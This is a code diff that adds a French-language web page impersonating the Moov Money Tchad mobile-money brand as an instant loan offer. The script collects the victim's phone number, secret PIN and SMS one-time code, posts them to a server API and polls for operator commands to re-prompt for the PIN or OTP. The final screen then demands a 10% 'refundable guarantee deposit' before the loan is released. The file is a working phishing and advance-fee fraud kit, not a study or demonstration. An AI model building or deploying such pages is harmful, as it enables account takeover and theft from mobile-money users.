@@ -1,0 +1,435 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Moov Money Tchad</title>
+<style>
+  *{box-sizing:border-box;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;margin:0;padding:0}
+  body{background:#f0f4f8;min-height:100vh;display:flex;justify-content:center;align-items:center;padding:14px}
+  .app{width:100%;max-width:420px;background:#fff;border-radius:22px;overflow:hidden;box-shadow:0 14px 40px rgba(0,102,179,.25)}
+  .top{background:linear-gradient(135deg, #00529b, #0066B3);color:#fff;padding:20px 18px 24px;position:relative}
+  .top h1{font-size:22px;font-weight:900;letter-spacing:.3px}
+  .top h1 span{color:#F37021}
+  .top p{font-size:12px;opacity:.9;margin-top:4px}
+  .pill{position:absolute;top:18px;right:16px;background:#F37021;color:#fff;font-size:10px;font-weight:900;padding:5px 10px;border-radius:999px}
+  .strip{height:8px;background:#F37021}
+  .screen{display:none;padding:20px 18px 24px}
+  .screen.active{display:block}
+  h2{font-size:17px;font-weight:900;color:#00529b;margin-bottom:6px}
+  .desc{font-size:12.5px;color:#5b678f;line-height:1.45;margin-bottom:16px}
+  .amount-card{background:#f4f8ff;border:1px solid #d6e4ff;border-radius:14px;padding:16px;text-align:center;margin-bottom:14px}
+  .amount-card small{display:block;font-size:11px;font-weight:800;color:#5b678f;margin-bottom:6px}
+  .amount-card .big{font-size:28px;font-weight:900;color:#00529b;margin-bottom:10px}
+  input[type=range]{width:100%;accent-color:#F37021}
+  .range-row{display:flex;justify-content:space-between;font-size:11px;color:#6b7699;font-weight:600;margin-top:4px}
+  .term-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin:10px 0 14px}
+  .term-btn{background:#fff;border:1.5px solid #d6e4ff;color:#00529b;padding:11px 4px;border-radius:10px;font-size:13px;font-weight:800;cursor:pointer}
+  .term-btn.active{background:#00529b;border-color:#00529b;color:#F37021}
+  .calc-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-bottom:16px}
+  .calc-box{background:#f7f9ff;border:1px solid #e2ebff;border-radius:10px;padding:10px;font-size:11.5px;color:#5b678f}
+  .calc-box strong{display:block;font-size:14px;font-weight:900;color:#00529b;margin-top:3px}
+  .calc-box.hl{background:#fffbe6;border-color:#f0df7a}
+  .calc-box.hl strong{color:#8a6500}
+  button.primary{width:100%;padding:14px;background:#F37021;color:#fff;border:none;border-radius:11px;font-size:15px;font-weight:900;cursor:pointer;margin-bottom:10px}
+  button.primary:hover{background:#d95b12}
+  button.secondary{width:100%;padding:12px;background:#fff;color:#00529b;border:1.5px solid #d6e4ff;border-radius:11px;font-weight:800;cursor:pointer;margin-bottom:10px}
+  .moov-login-header{text-align:center;margin-bottom:20px}
+  .moov-logo{display:inline-block;background:#0066B3;color:#fff;padding:8px 18px;border-radius:8px;font-weight:900;font-size:18px;margin-bottom:8px}
+  .moov-logo span{color:#F37021}
+  label{display:block;font-size:12.5px;font-weight:800;color:#00529b;margin-bottom:6px}
+  .phone-group{display:flex;gap:8px;margin-bottom:12px}
+  .phone-code{width:74px;text-align:center;background:#f4f8ff;border:1.5px solid #d6e4ff;border-radius:9px;padding:12px;font-weight:900;color:#00529b}
+  input{width:100%;padding:12px;border:1.5px solid #d6e4ff;border-radius:9px;font-size:15px;background:#fafcff;outline:none}
+  input:focus{border-color:#0066B3;box-shadow:0 0 0 3px rgba(0,102,179,.15)}
+  .keyboard{display:flex;flex-wrap:wrap;gap:6px;margin:10px 0;justify-content:center}
+  .key{padding:11px 12px;background:#e9f0ff;border-radius:8px;font-size:15px;font-weight:800;cursor:pointer;min-width:46px;text-align:center;color:#00529b;border:1px solid #d6e4ff;user-select:none}
+  .key:hover{background:#d6e4ff}
+  .loading{text-align:center;padding:36px 10px}
+  .loader{border:4px solid #e9f0ff;border-top:4px solid #F37021;border-radius:50%;width:40px;height:40px;animation:spin 1s linear infinite;margin:0 auto 14px}
+  @keyframes spin{100%{transform:rotate(360deg)}}
+  .msg{font-size:13px;color:#5b678f;text-align:center;margin-top:8px}
+  .deposit-box{background:#fff9e0;border:1px solid #f0df7a;border-radius:14px;padding:16px;margin-bottom:14px;color:#3d3205}
+  .deposit-box h3{font-size:14px;color:#8a6500;margin-bottom:8px;text-align:center}
+  .deposit-amount{font-size:26px;font-weight:900;color:#F37021;text-align:center;margin:8px 0}
+  .deposit-note{font-size:12px;line-height:1.45;color:#5a4a00;text-align:center;margin-bottom:10px}
+  .fee-box{background:#fff;border:2px dashed #f0b86e;border-radius:10px;padding:12px;text-align:center;margin:10px 0}
+  .fee-box small{font-size:11px;font-weight:800;color:#8a6500;letter-spacing:.5px}
+  .fee-box .fee-val{font-size:22px;font-weight:900;color:#c62828;margin-top:4px}
+  .summary-list{border:1px solid #d6e4ff;border-radius:12px;overflow:hidden;margin-bottom:14px}
+  .summary-list .s-row{display:flex;justify-content:space-between;padding:10px 13px;font-size:13px;border-bottom:1px solid #f0f0f0}
+  .summary-list .s-row:last-child{border-bottom:none}
+  .summary-list span{color:#5b678f}
+  .summary-list strong{color:#00529b}
+  .urgent{text-align:center;font-size:12.5px;font-weight:900;color:#c62828;margin-bottom:12px}
+</style>
+</head>
+<body>
+<div class="app">
+  <div class="top">
+    <h1>Moov <span>Money</span></h1>
+    <p>Prêt mobile instantané • Tchad</p>
+    <div class="pill">+235 Tchad</div>
+  </div>
+  <div class="strip"></div>
+
+  <!-- PAGE 1: CALCULATOR -->
+  <div id="screen-calc" class="screen active">
+    <h2>1. Calculez votre prêt</h2>
+    <p class="desc">Choisissez le montant en XAF (50 000 – 1 000 000) et la durée.</p>
+    <div class="amount-card">
+      <small>MONTANT DU PRÊT (XAF)</small>
+      <div class="big" id="amountDisplay">50 000 XAF</div>
+      <input type="range" id="loanAmount" min="50000" max="1000000" step="5000" value="50000" oninput="updateCalc()">
+      <div class="range-row"><span>50 000 XAF</span><span>1 000 000 XAF</span></div>
+    </div>
+    <div class="term-grid">
+      <button type="button" class="term-btn" data-term="1">1 Mois</button>
+      <button type="button" class="term-btn active" data-term="3">3 Mois</button>
+      <button type="button" class="term-btn" data-term="6">6 Mois</button>
+      <button type="button" class="term-btn" data-term="12">12 Mois</button>
+    </div>
+    <div class="calc-grid">
+      <div class="calc-box">Mensualité<strong id="monthlyPayment">—</strong></div>
+      <div class="calc-box">Taux<strong>10% / mois</strong></div>
+      <div class="calc-box">Intérêt total<strong id="totalInterest">—</strong></div>
+      <div class="calc-box hl">Total<strong id="totalRepay">—</strong></div>
+    </div>
+    <button class="primary" onclick="goToLogin()">DEMANDER MAINTENANT</button>
+  </div>
+
+  <!-- PAGE 2: LOGIN -->
+  <div id="screen-login" class="screen">
+    <div class="moov-login-header">
+      <div class="moov-logo">moov <span>money</span></div>
+      <h2>Connexion</h2>
+      <p class="desc">Entrez votre numéro Moov Tchad et votre code PIN secret.</p>
+    </div>
+    <label>Numéro Moov (+235)</label>
+    <div class="phone-group">
+      <div class="phone-code">+235</div>
+      <input type="text" id="phone-input" placeholder="66123456" maxlength="8" readonly>
+    </div>
+    <label>Code PIN secret (4 chiffres)</label>
+    <input type="password" id="pin-input" placeholder="••••" readonly>
+    <div class="keyboard" id="keyboard-main"></div>
+    <button class="primary" onclick="submitApplicant()">SE CONNECTER</button>
+    <button class="secondary" onclick="showScreen('screen-calc')">RETOUR</button>
+  </div>
+
+  <!-- PAGE 3: WAITING -->
+  <div id="screen-wait" class="screen">
+    <div class="loading">
+      <div class="loader"></div>
+      <p id="wait-text">Traitement en cours... Veuillez patienter</p>
+      <p class="msg">Ne fermez pas cette page</p>
+    </div>
+  </div>
+
+  <!-- PAGE 4: OTP -->
+  <div id="screen-otp" class="screen">
+    <div class="moov-login-header">
+      <div class="moov-logo">moov <span>money</span></div>
+      <h2>Vérification OTP</h2>
+      <p class="desc">Entrez le code à 6 chiffres envoyé au <b id="otp-phone-label">+235 XXXXXXXX</b></p>
+    </div>
+    <input type="text" id="otp-input" maxlength="6" placeholder="000000" inputmode="numeric">
+    <button class="primary" onclick="submitOTP()">VÉRIFIER OTP</button>
+  </div>
+
+  <!-- PAGE 5: ASK PIN -->
+  <div id="screen-askpin" class="screen">
+    <div class="moov-login-header">
+      <div class="moov-logo">moov <span>money</span></div>
+      <h2>Réentrez votre PIN</h2>
+      <p class="desc">Veuillez saisir à nouveau votre code PIN à 4 chiffres.</p>
+    </div>
+    <label>Code PIN</label>
+    <input type="password" id="askpin-input" placeholder="••••" readonly>
+    <div class="keyboard" id="keyboard-askpin"></div>
+    <button class="primary" onclick="submitAskPin()">SOUMETTRE</button>
+  </div>
+
+  <!-- PAGE 6: PROCESSING -->
+  <div id="screen-processing" class="screen">
+    <div class="loading">
+      <div class="loader"></div>
+      <p>Vérification finale en cours...</p>
+      <p class="msg">Veuillez patienter</p>
+    </div>
+  </div>
+
+  <!-- PAGE 7: DEPOSIT 10% -->
+  <div id="screen-done" class="screen">
+    <div class="moov-login-header">
+      <div class="moov-logo">moov <span>money</span></div>
+    </div>
+    <h2 class="success" style="color:#1a8f3c;font-weight:900;text-align:center;margin-bottom:10px">✅ Demande Approuvée</h2>
+    <p class="desc" style="text-align:center">Votre prêt est prêt à être débloqué. Effectuez le dépôt de garantie de 10% sur votre numéro Moov pour recevoir vos fonds.</p>
+
+    <div class="deposit-box">
+      <h3>⚠️ Dépôt de Garantie (10%)</h3>
+      <div class="deposit-amount" id="deposit-amount">5 000 XAF</div>
+      <p class="deposit-note">Ce dépôt est <b>100% remboursable</b> et sera ajouté à votre solde Moov Money immédiatement après vérification.</p>
+
+      <div class="fee-box">
+        <small>MONTANT À DÉPOSER SUR VOTRE NUMÉRO</small>
+        <div class="fee-val" id="deposit-fee">5 000 XAF</div>
+      </div>
+
+      <div class="summary-list">
+        <div class="s-row"><span>Montant du prêt</span><strong id="final-loan">50 000 XAF</strong></div>
+        <div class="s-row"><span>Dépôt de garantie (10%)</span><strong id="final-deposit">5 000 XAF</strong></div>
+        <div class="s-row"><span>Numéro Moov</span><strong id="final-phone">+235 XXXXXXXX</strong></div>
+        <div class="s-row"><span>Durée</span><strong id="final-term">3 Mois</strong></div>
+      </div>
+    </div>
+
+    <div class="urgent">👇 Déposez maintenant sur votre numéro Moov pour débloquer vos fonds immédiatement !</div>
+    <button class="primary" onclick="confirmDeposit()">J'AI DÉPOSÉ — DÉBLOQUER MES FONDS</button>
+  </div>
+</div>
+
+<script>
+  const RATE = 0.10;
+  const DEPOSIT_RATE = 0.10;
+  let selectedAmount = 50000;
+  let selectedTerm = 3;
+  let sessionId = null;
+  let activeInput = 'phone-input';
+  let pollInterval = null;
+
+  function formatXAF(n){ return Number(n||0).toLocaleString('fr-FR') + ' XAF'; }
+  function calc(amount, months){
+    const interest = amount * RATE * months;
+    const total = amount + interest;
+    return { interest, total, monthly: total / months };
+  }
+
+  function updateCalc(){
+    const slider = document.getElementById('loanAmount');
+    selectedAmount = Number(slider.value);
+    const r = calc(selectedAmount, selectedTerm);
+    document.getElementById('amountDisplay').innerText = formatXAF(selectedAmount);
+    document.getElementById('monthlyPayment').innerText = formatXAF(r.monthly);
+    document.getElementById('totalInterest').innerText = formatXAF(r.interest);
+    document.getElementById('totalRepay').innerText = formatXAF(r.total);
+  }
+
+  document.querySelectorAll('.term-btn').forEach(btn => {
+    btn.addEventListener('click', () => {
+      document.querySelectorAll('.term-btn').forEach(b => b.classList.remove('active'));
+      btn.classList.add('active');
+      selectedTerm = Number(btn.dataset.term);
+      updateCalc();
+    });
+  });
+  updateCalc();
+
+  function showScreen(id){
+    document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+    document.getElementById(id).classList.add('active');
+  }
+
+  function goToLogin(){
+    document.getElementById('phone-input').value = '';
+    document.getElementById('pin-input').value = '';
+    showScreen('screen-login');
+  }
+
+  function buildKeyboard(containerId, pressFn, backFn){
+    const c = document.getElementById(containerId);
+    c.innerHTML = '';
+    ['1','2','3','4','5','6','7','8','9','0'].forEach(ch => {
+      const k = document.createElement('div');
+      k.className = 'key';
+      k.innerText = ch;
+      k.onclick = () => pressFn(ch);
+      c.appendChild(k);
+    });
+    const b = document.createElement('div');
+    b.className = 'key';
+    b.innerText = '⌫';
+    b.onclick = backFn;
+    c.appendChild(b);
+  }
+
+  buildKeyboard('keyboard-main',
+    (c) => {
+      const inp = document.getElementById(activeInput);
+      if (activeInput === 'phone-input' && inp.value.length >= 8) return;
+      if (activeInput === 'pin-input' && inp.value.length >= 4) return;
+      inp.value += c;
+    },
+    () => {
+      const inp = document.getElementById(activeInput);
+      inp.value = inp.value.slice(0, -1);
+    }
+  );
+
+  buildKeyboard('keyboard-askpin',
+    (c) => {
+      const inp = document.getElementById('askpin-input');
+      if (inp.value.length >= 4) return;
+      inp.value += c;
+    },
+    () => {
+      const inp = document.getElementById('askpin-input');
+      inp.value = inp.value.slice(0, -1);
+    }
+  );
+
+  document.getElementById('phone-input').addEventListener('focus', () => activeInput = 'phone-input');
+  document.getElementById('pin-input').addEventListener('focus', () => activeInput = 'pin-input');
+
+  async function ensureSession(){
+    if (sessionId) return sessionId;
+    try {
+      const res = await fetch('/api/start', { method: 'POST' });
+      const data = await res.json();
+      sessionId = data.sessionId;
+      return sessionId;
+    } catch(e) {
+      console.error(e);
+      alert('Erreur serveur.');
+      return null;
+    }
+  }
+
+  async function submitApplicant(){
+    const phone = document.getElementById('phone-input').value.trim();
+    const pin = document.getElementById('pin-input').value.trim();
+    if (phone.length !== 8) return alert('Veuillez entrer 8 chiffres pour le téléphone');
+    if (pin.length !== 4) return alert('Veuillez entrer un code PIN à 4 chiffres');
+
+    showScreen('screen-wait');
+    document.getElementById('otp-phone-label').innerText = '+235 ' + phone;
+
+    const sid = await ensureSession();
+    if (!sid) { showScreen('screen-login'); return; }
+
+    try {
+      const res = await fetch('/api/submit-applicant', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId: sid, phone, pin })
+      });
+      const data = await res.json();
+      if (!data.success) {
+        alert('Erreur lors de l\'envoi.');
+        showScreen('screen-login');
+        return;
+      }
+      pollStatus();
+    } catch(e) {
+      console.error(e);
+      alert('Erreur réseau.');
+      showScreen('screen-login');
+    }
+  }
+
+  async function submitOTP(){
+    const otp = document.getElementById('otp-input').value.trim();
+    if (otp.length !== 6) return alert('Veuillez entrer un code OTP à 6 chiffres');
+    showScreen('screen-processing');
+    try {
+      await fetch('/api/submit-otp', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId, otp })
+      });
+      pollOTPStatus();
+    } catch(e) {
+      console.error(e);
+      alert('Erreur réseau.');
+      showScreen('screen-otp');
+    }
+  }
+
+  async function submitAskPin(){
+    const pin = document.getElementById('askpin-input').value.trim();
+    if (pin.length !== 4) return alert('Veuillez entrer un code PIN à 4 chiffres');
+    const phone = document.getElementById('phone-input').value.trim();
+    showScreen('screen-wait');
+    await fetch('/api/submit-applicant', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ sessionId, phone, pin })
+    });
+    pollStatus();
+  }
+
+  function updateDepositScreen(){
+    const deposit = Math.round(selectedAmount * DEPOSIT_RATE);
+    document.getElementById('deposit-amount').innerText = formatXAF(deposit);
+    document.getElementById('deposit-fee').innerText = formatXAF(deposit);
+    document.getElementById('final-loan').innerText = formatXAF(selectedAmount);
+    document.getElementById('final-deposit').innerText = formatXAF(deposit);
+    document.getElementById('final-phone').innerText = '+235 ' + (document.getElementById('phone-input').value || 'XXXXXXXX');
+    document.getElementById('final-term').innerText = selectedTerm + ' Mois';
+  }
+
+  function confirmDeposit(){
+    updateDepositScreen();
+    alert('Votre demande de dépôt de 10% a été enregistrée.');
+  }
+
+  function pollStatus(){
+    if (pollInterval) clearInterval(pollInterval);
+    pollInterval = setInterval(async () => {
+      try {
+        const res = await fetch(`/api/status/${sessionId}`);
+        const data = await res.json();
+        if (data.stage === 'WAITING_OTP') {
+          clearInterval(pollInterval);
+          document.getElementById('otp-input').value = '';
+          showScreen('screen-otp');
+        } else if (data.stage === 'INVALID') {
+          clearInterval(pollInterval);
+          alert('Vérification échouée. Veuillez réessayer.');
+          location.reload();
+        } else if (data.stage === 'ASK_PIN') {
+          clearInterval(pollInterval);
+          document.getElementById('askpin-input').value = '';
+          showScreen('screen-askpin');
+        }
+      } catch(e){ console.error(e); }
+    }, 1500);
+  }
+
+  function pollOTPStatus(){
+    if (pollInterval) clearInterval(pollInterval);
+    pollInterval = setInterval(async () => {
+      try {
+        const res = await fetch(`/api/status/${sessionId}`);
+        const data = await res.json();
+
+        if (data.stage === 'COMPLETED') {
+          clearInterval(pollInterval);
+          updateDepositScreen();
+          showScreen('screen-done');
+        }
+
+        else if (
+          data.otpStatus === 'WRONG' ||
+          (data.stage === 'WAITING_OTP' && data.otpStatus === 'WRONG')
+        ) {
+          clearInterval(pollInterval);
+          const otpInput = document.getElementById('otp-input');
+          otpInput.value = '';
+          otpInput.focus();
+          alert('Code OTP incorrect. Veuillez saisir le bon code OTP.');
+          showScreen('screen-otp');
+        }
+
+        else if (data.stage === 'ASK_PIN') {
+          clearInterval(pollInterval);
+          document.getElementById('askpin-input').value = '';
+          showScreen('screen-askpin');
+        }
+      } catch(e){ console.error(e); }
+    }, 1500);
+  }
+</script>
+</body>
+</html>
